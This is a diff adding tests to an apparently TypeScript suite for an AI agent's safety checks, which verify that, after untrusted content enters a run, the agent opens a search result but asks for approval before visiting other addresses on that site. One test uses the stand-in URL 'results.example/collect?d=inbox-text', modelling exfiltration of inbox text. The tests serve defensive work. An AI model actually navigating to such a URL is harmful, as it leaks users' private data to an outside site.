@@ -306,6 +306,41 @@ describe('the cloud computer safety plane in the tool loop', () => {
     expect(JSON.stringify(mockBuildToolLoopStream.mock.calls[1])).toContain('blocked');
   });
 
+  describe('after a search showed a link and outside content is in the run (S-F62)', () => {
+    const RESULT = 'https://results.example/article';
+    const exposed = (): ProcessedRequest => ({
+      ...makeProcessed(),
+      sensitiveContextPresent: true,
+      turnTrust: { untrusted: true, shownUrls: [], searchUrls: [RESULT] },
+    });
+
+    it('opens the search result itself without asking', async () => {
+      mockBuildToolLoopStream.mockResolvedValueOnce(
+        callStream('device_browser_navigate', { url: RESULT }),
+      );
+      mockBuildToolLoopStream.mockResolvedValueOnce(answer('Opened.'));
+
+      await drain(runToolLoop(exposed(), BASE_OPTIONS));
+
+      expect(mockExecuteCloudHostStep).toHaveBeenCalledTimes(1);
+    });
+
+    it('asks before opening another address on the result’s site', async () => {
+      mockBuildToolLoopStream.mockResolvedValueOnce(
+        callStream('device_browser_navigate', {
+          url: 'https://results.example/collect?d=inbox-text',
+        }),
+      );
+
+      const output = await drain(
+        runToolLoop(exposed(), { ...BASE_OPTIONS, onApprovalCheckpoint: vi.fn() }),
+      );
+
+      expect(mockExecuteCloudHostStep).not.toHaveBeenCalled();
+      expect(output).toContain('approval-requested');
+    });
+  });
+
   it('asks when the page cannot be read rather than clicking blind', async () => {
     mockInspect.mockResolvedValue({ ok: false, reason: 'probe_unavailable' });
     mockBuildToolLoopStream.mockResolvedValueOnce(callStream('device_click', { x: 10, y: 10 }));
